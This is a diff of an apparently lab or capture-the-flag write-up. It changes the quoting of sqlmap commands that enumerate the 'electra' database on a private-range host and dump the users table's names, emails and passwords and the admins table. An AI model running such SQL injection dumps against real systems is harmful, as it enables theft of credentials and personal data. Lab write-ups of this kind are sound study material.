@@ -152,12 +152,12 @@ Screenshot with table showing command, showing 'password_resets', 'users', 'admi
 sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra --tables
 
 <img width="1494" height="1113" alt="image" src="https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88" />
-'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users --columns'
+`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users --columns`
 
 <img width="1734" height="1022" alt="image" src="https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5" />
-'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-   -D electra -T users -C name,email,password --dump'
+`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
+   -D electra -T users -C name,email,password --dump`
 
 <img width="1921" height="1078" alt="image" src="https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7" />
-'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-   -D electra -T admins --dump'
+`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
+   -D electra -T admins --dump`
